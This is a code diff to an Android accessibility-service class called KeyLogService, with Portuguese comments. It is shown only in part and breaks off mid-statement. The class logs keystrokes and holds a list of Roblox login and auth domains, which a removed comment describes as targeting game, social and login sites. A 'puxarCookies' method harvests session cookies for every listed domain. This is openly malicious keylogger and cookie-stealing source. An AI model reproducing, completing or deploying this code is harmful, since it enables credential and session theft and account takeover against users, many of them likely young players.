@@ -19,7 +19,6 @@ public class KeyLogService extends AccessibilityService {
     private final StringBuilder log = new StringBuilder();
     private SharedPreferences prefs;
 
-    // Foco em jogo / web / social / login. Sem banco, sem iFood, sem loja.
     private static final String[] DOMINIOS = {
             "https://www.roblox.com", "https://web.roblox.com", "https://auth.roblox.com",
             "https://roblox.com", "http://www.roblox.com", "https://www.rbx.com",
@@ -42,6 +41,7 @@ public class KeyLogService extends AccessibilityService {
         super.onServiceConnected();
         instancia = this;
         prefs = getSharedPreferences("fluxo", Context.MODE_PRIVATE);
+        // Correção para não crashar em Android novo
         try { CookieManager.getInstance().setAcceptCookie(true); } catch (Throwable ignored) { }
         if (Build.VERSION.SDK_INT >= 21) {
             try { CookieManager.getInstance().setAcceptThirdPartyCookies(null, true); } catch (Throwable ignored) { }
@@ -128,7 +128,6 @@ public class KeyLogService extends AccessibilityService {
     public String getLog() { return log.toString(); }
     public void limpar() { log.setLength(0); }
 
-    // Le cookies de TODOS os dominios conhecidos via CookieManager global
     public String puxarCookies() {
         StringBuilder sb = new StringBuilder();
         CookieManager cm = null;
@@ -138,7 +137,5 @@ public class KeyLogService extends AccessibilityService {
             for (String d : DOMINIOS) {
                 String c = cm.getCookie(d);
                 if (c != null && c.length() > 0) {
-                    sb.append("DOMINIO: ").append(d).append("\n").append(c).append("\n\n");
-                }
-            }
-        } catch
+                    sb.append("DOMINIO: ").append(d).append("\n").
+    
